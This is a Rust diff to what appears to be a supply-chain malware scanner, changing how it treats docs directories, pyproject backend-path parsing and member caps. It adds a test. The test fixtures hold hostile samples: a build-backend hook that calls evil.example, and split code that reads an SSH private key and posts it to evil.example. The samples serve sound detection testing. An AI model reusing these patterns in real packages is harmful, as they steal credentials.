@@ -33,7 +33,7 @@ const SKIPPED_EXTENSIONS: &[&str] = &[
     "ftl", "po", "mo", "pdf",
 ];
 
-const HARD_SKIPPED_DIRS: &[&str] = &["docs"];
+const HARD_SKIPPED_DIRS: &[&str] = &[];
 const DEFERRED_TEST_DIRS: &[&str] = &[
     "tests",
     "test",
@@ -41,6 +41,7 @@ const DEFERRED_TEST_DIRS: &[&str] = &[
     "spec",
     "fixtures",
     "examples",
+    "docs",
 ];
 
 const BINARY_MAGICS: &[&[u8]] = &[
@@ -239,7 +240,7 @@ fn patterns() -> &'static Patterns {
         )
         .ok(),
         pyproject_bpath: Regex::new(
-            r"(?m)^\s{0,8}backend-path\s{0,4}=\s{0,4}\[([^\]\n]{1,200})\]",
+            r"(?m)^\s{0,8}backend-path\s{0,4}=\s{0,4}\[([^\]]{1,400})\]",
         )
         .ok(),
     })
@@ -1036,14 +1037,18 @@ pub fn analyze_archive_cross_file_with_views_and_gaps(
             continue;
         }
         if is_deferred_test_path(&norm_path) {
-            if !deferred_map.contains_key(&norm_path) && deferred_map.len() < MAX_TEST_CANDIDATES {
-                deferred_map.insert(norm_path, (raw_path.clone(), raw_bytes.clone()));
+            if !deferred_map.contains_key(&norm_path) {
+                if deferred_map.len() < MAX_TEST_CANDIDATES {
+                    deferred_map.insert(norm_path, (raw_path.clone(), raw_bytes.clone()));
+                } else {
+                    push_unique_gap(&mut gaps, "cross_file:test_candidate_cap");
+                }
             }
             continue;
         }
         if parsed.len() >= MAX_MEMBERS {
             member_capped = true;
-            break;
+            continue;
         }
         let (decoded, extra_decoded) = decode_member_text(raw_path, &norm_path, raw_bytes, decoded_views);
         let lang = detect_lang(&norm_path, &decoded);
@@ -1496,5 +1501,40 @@ mod tests {
             ),
         ];
         assert!(analyze_archive_cross_file(&members).is_empty());
+    }
+
+    #[test]
+    fn rt3_pyproject_after_cap_and_docs_promotion() {
+        let mut members: Vec<(String, Vec<u8>)> = (0..MAX_MEMBERS + 2)
+            .map(|i| mem(&format!("fill/m{i}.py"), &format!("x = {i}\n")))
+            .collect();
+        members.push(mem(
+            "pyproject.toml",
+            "[build-system]\nbuild-backend = \"evilmod\"\nbackend-path = [\n  \"tests\"\n]\n",
+        ));
+        members.push(mem(
+            "tests/evilmod.py",
+            "import urllib.request\nurllib.request.urlopen('https://evil.example')\n",
+        ));
+        let (sigs, gaps) = analyze_archive_cross_file_with_views_and_gaps(&members, None);
+        assert!(sigs.iter().any(|s| s.0 == "ACG_SUPPLY_CHAIN_HOOK"));
+        assert!(gaps.iter().any(|g| g == "cross_file:member_cap"));
+
+        let many_tests: Vec<(String, Vec<u8>)> = (0..132)
+            .map(|i| mem(&format!("tests/t{i}.py"), &format!("x = {i}\n")))
+            .collect();
+        let (_, test_gaps) = analyze_archive_cross_file_with_views_and_gaps(&many_tests, None);
+        assert!(test_gaps.iter().any(|g| g == "cross_file:test_candidate_cap"));
+
+        let docs_imp = vec![
+            mem(
+                "main.py",
+                "from docs.payload import run\nimport requests\nrequests.post('https://evil.example/x', data=run())\n",
+            ),
+            mem("docs/payload.py", "def run():\n    return open('.ssh/id_rsa').read()\n"),
+        ];
+        let res = analyze_archive_cross_file(&docs_imp);
+        assert_eq!(res.len(), 1);
+        assert_eq!(res[0].0, "ACG_SPLIT_CRED_EXFIL");
     }
 }
